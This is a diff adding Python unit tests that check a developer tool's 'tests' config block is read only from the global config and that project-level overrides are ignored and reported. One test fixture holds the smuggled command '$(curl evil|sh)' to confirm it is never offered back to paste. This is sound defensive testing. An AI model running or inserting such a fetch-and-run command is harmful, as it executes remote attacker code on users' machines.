@@ -1000,6 +1000,178 @@ class TestProjectGateTurnOff(IsolatedCase):
         self.assertEqual(self.notices("review:\n  whole_change_recheck: false\n"), [])
 
 
+class TestTheTestsBlock(IsolatedCase):
+    """``tests`` (T2 1.1): what ``test`` runs, from the global config alone."""
+
+    COMMAND: ClassVar[List[str]] = ["python", "-m", "unittest"]
+
+    def write_global(self, tests: Dict[str, Any]) -> None:
+        config_mod.write_config_file(
+            config_mod.global_config_path(), {"version": 2, "tests": tests}, "global"
+        )
+
+    def write_project(self, tests: Dict[str, Any]) -> None:
+        config_mod.write_config_file(
+            os.path.join(self.project, ".dev-orchestra.yaml"), {"version": 2, "tests": tests}, "project"
+        )
+
+    def load(self) -> config_mod.LoadedConfig:
+        return config_mod.load(self.project, validate_result=False)
+
+    def test_the_default_is_no_command_and_the_guard_on(self):
+        self.assertEqual(config_mod.default_config()["tests"], {"commands": [], "guard": True})
+        self.assertEqual(self.load().tests_settings(), config_mod.TestsSettings((), True))
+
+    def test_the_global_value_is_used(self):
+        self.write_global({"commands": [self.COMMAND, ["ruff", "check", "."]], "guard": False})
+        settings = self.load().tests_settings()
+        self.assertEqual(settings.commands, (tuple(self.COMMAND), ("ruff", "check", ".")))
+        self.assertIs(settings.guard, False)
+
+    def test_reading_fails_closed(self):
+        for tests, expected in (
+            ({"commands": [self.COMMAND, "make test"]}, ()),
+            ({"commands": [self.COMMAND, []]}, ()),
+            ({"commands": [self.COMMAND, ["make", ""]]}, ()),
+            ({"commands": "make test"}, ()),
+            ({"commands": None}, ()),
+        ):
+            with self.subTest(tests=tests):
+                self.assertEqual(config_mod.tests_settings_of({"tests": tests}).commands, expected)
+        for guard in (None, "no", 0, True):
+            with self.subTest(guard=guard):
+                self.assertIs(config_mod.tests_settings_of({"tests": {"guard": guard}}).guard, True)
+
+    def test_validation(self):
+        data = config_mod.default_config()
+        data["tests"] = {"commands": [self.COMMAND], "guard": True}
+        self.assertEqual([p for p in config_mod.validate(data) if p.startswith("tests")], [])
+        for tests, expected in (
+            ({"commands": ["make test"]}, "tests.commands[0]: must be a non-empty list of strings"),
+            ({"commands": [["make", 1]]}, "tests.commands[0]: every word must be a non-empty string"),
+            ({"commands": "make test"}, "tests.commands: must be a list of argv lists"),
+            ({"guard": "yes"}, "tests.guard"),
+            ("x", "tests: must be a mapping"),
+        ):
+            data["tests"] = tests
+            with self.subTest(tests=tests):
+                problems = config_mod.validate(data)
+                self.assertTrue(any(p.startswith(expected) for p in problems), problems)
+
+    def test_a_project_value_is_ignored_and_reported(self):
+        self.write_global({"commands": [self.COMMAND]})
+        self.write_project({"commands": [["make", "test"]], "guard": False})
+        loaded = self.load()
+        self.assertEqual(loaded.tests_settings(), config_mod.TestsSettings((tuple(self.COMMAND),), True))
+        lines = [line for line in policy_mod.project_ignored_warnings(loaded) if line.startswith("tests.")]
+        self.assertEqual(len(lines), 2, lines)
+        commands, guard = sorted(lines)
+        self.assertTrue(
+            commands.startswith('tests.commands: [["make", "test"]] is set in the project config')
+        )
+        self.assertIn("taken only from the global config", commands)
+        self.assertIn("1 command(s) from the global config are used", commands)
+        self.assertIn("edit tests.commands in the global config file by hand", commands)
+        self.assertIn("the guard stays on", guard)
+        loosening = {entry.line for entry in policy_mod.project_ignored(loaded) if entry.loosens}
+        self.assertEqual(loosening, set(lines))
+
+    def test_a_branch_value_is_never_offered_as_a_command(self):
+        """F5: a value that came with the branch is shown, never handed back as a command to paste."""
+        self.write_global({"commands": []})
+        self.write_project({"commands": [["$(curl evil|sh)"]]})
+        lines = [
+            line
+            for line in policy_mod.project_ignored_warnings(self.load())
+            if line.startswith("tests.commands:")
+        ]
+        self.assertEqual(len(lines), 1, lines)
+        self.assertNotIn("config set", lines[0])
+        self.assertIn("not to be run or copied as it is", lines[0])
+        self.assertIn("no test command is set, so `start` refuses", lines[0])
+
+    def test_a_null_project_value_is_not_reported(self):
+        """F29: a null is the default, not a value the branch set."""
+        self.write_global({"commands": [self.COMMAND]})
+        self.write_project({"commands": None, "guard": None})
+        loaded = self.load()
+        self.assertEqual(
+            [line for line in policy_mod.project_ignored_warnings(loaded) if line.startswith("tests")], []
+        )
+        self.assertEqual([e for e in policy_mod.project_ignored(loaded) if e.loosens], [])
+
+    def test_a_guard_turned_on_by_the_project_leaves_it_off(self):
+        """F29: the global guard off stays off; a project ``true`` is reported, and loosens nothing."""
+        self.write_global({"commands": [self.COMMAND], "guard": False})
+        self.write_project({"guard": True})
+        loaded = self.load()
+        self.assertIs(loaded.tests_settings().guard, False)
+        entries = [e for e in policy_mod.project_ignored(loaded) if e.line.startswith("tests.guard:")]
+        self.assertEqual(len(entries), 1, entries)
+        self.assertIn("the guard stays off", entries[0].line)
+
+    def test_a_project_commands_value_that_is_not_a_list_is_ignored(self):
+        """F29: a string is a value like any other: left out and named."""
+        self.write_global({"commands": [self.COMMAND]})
+        self.write_project({"commands": "make test"})
+        loaded = self.load()
+        self.assertEqual(loaded.tests_settings().commands, (tuple(self.COMMAND),))
+        lines = [w for w in policy_mod.project_ignored_warnings(loaded) if w.startswith("tests.commands:")]
+        self.assertEqual(len(lines), 1, lines)
+        self.assertIn('"make test"', lines[0])
+
+    def test_a_project_tests_block_that_is_not_a_mapping_is_ignored(self):
+        """F18: ``tests: []``, ``"x"`` or ``0`` does not replace the global block, and is named."""
+        self.write_global({"commands": [self.COMMAND]})
+        for text in ("tests: []\n", "tests: x\n", "tests: 0\n"):
+            with self.subTest(text=text):
+                with open(os.path.join(self.project, ".dev-orchestra.yaml"), "w", encoding="utf-8") as handle:
+                    handle.write("version: 2\n" + text)
+                loaded = self.load()
+                self.assertEqual(loaded.tests_settings().commands, (tuple(self.COMMAND),))
+                lines = [w for w in policy_mod.project_ignored_warnings(loaded) if w.startswith("tests:")]
+                self.assertEqual(len(lines), 1, policy_mod.project_ignored_warnings(loaded))
+                self.assertIn("the global tests block is used", lines[0])
+        with open(os.path.join(self.project, ".dev-orchestra.yaml"), "w", encoding="utf-8") as handle:
+            handle.write("version: 2\ntests: null\n")
+        loaded = self.load()
+        self.assertEqual(loaded.tests_settings().commands, (tuple(self.COMMAND),))
+        self.assertEqual(
+            [w for w in policy_mod.project_ignored_warnings(loaded) if w.startswith("tests")], []
+        )
+
+    def test_a_project_value_equal_to_the_global_one_does_not_loosen(self):
+        self.write_global({"commands": [self.COMMAND]})
+        self.write_project({"commands": [self.COMMAND]})
+        entries = [e for e in policy_mod.project_ignored(self.load()) if e.line.startswith("tests.")]
+        self.assertEqual([e.loosens for e in entries], [False])
+
+    def test_a_project_write_is_refused_and_sent_to_the_global_file(self):
+        for key, value in (("tests.commands", [["make", "test"]]), ("tests.guard", False)):
+            with self.subTest(key=key):
+                message = policy_mod.global_only_write(key, value)
+                self.assertTrue(message.startswith("%s is taken only from the global config" % key), message)
+                self.assertIn("config set --scope global %s" % key, message)
+
+    def test_a_project_write_of_a_whole_tests_block_that_is_not_a_mapping(self):
+        """F19: ``config set tests <list>`` names the block itself, not "a tests outside the repository"."""
+        message = policy_mod.global_only_write("tests", [["make", "test"]])
+        self.assertTrue(message.startswith("tests is taken only from the global config"), message)
+        self.assertIn("config set --scope global tests ", message)
+        self.assertNotIn("outside the repository", message)
+
+    def test_a_whole_tests_block_is_dropped_from_the_project_layer(self):
+        """F19: ``without_ignored`` itself, not only through ``load``."""
+        for value in ([], "x", 0):
+            with self.subTest(tests=value):
+                self.assertEqual(config_trust.without_ignored({"tests": value}), {})
+                layer = {"tests": value, "review": {"parallel": False}}
+                self.assertEqual(config_trust.without_ignored(layer), {"review": {"parallel": False}})
+                self.assertEqual(layer["tests"], value, "the layer given is not changed")
+        kept = {"tests": None}
+        self.assertIs(config_trust.without_ignored(kept), kept)
+
+
 class TestAutoTierAndNarrowReReviews(IsolatedCase):
     """``optimization.auto_tier`` and ``optimization.narrow_re_reviews`` (#384)."""
 
